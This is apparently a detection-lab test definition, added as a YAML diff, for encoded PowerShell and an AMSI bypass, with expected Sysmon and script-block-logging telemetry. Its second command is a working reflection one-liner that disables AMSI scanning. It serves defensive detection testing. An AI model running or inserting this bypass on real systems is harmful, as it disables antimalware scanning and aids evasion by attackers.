@@ -1,0 +1,28 @@
+﻿id: ADLAB-009
+name: Encoded PowerShell and AMSI Bypass
+technique: T1059.001
+secondary_techniques:
+  - T1685
+tactic: defense-impairment
+tool: PowerShell / AMSI bypass test strings
+objective: Execute a base64-encoded PowerShell command and a script block that references AMSI internals, then verify process-creation and script-block-logging detections.
+destructive: false
+commands:
+  - runner: powershell
+    command: $c = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('Write-Output "ADLAB encoded test"')); powershell.exe -NoProfile -EncodedCommand $c
+  - runner: powershell
+    command: powershell.exe -NoProfile -Command "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+expected_telemetry:
+  - source: Sysmon
+    event_id: 1
+    notes: powershell.exe command line containing -EncodedCommand
+  - source: PowerShell Operational
+    event_id: 4104
+    notes: ScriptBlockText referencing AmsiUtils / amsiInitFailed
+detections:
+  - powershell_encoded_command
+  - amsi_bypass_scriptblock
+cleanup: []
+references:
+  - https://attack.mitre.org/techniques/T1059/001/
+  - https://attack.mitre.org/techniques/T1685/
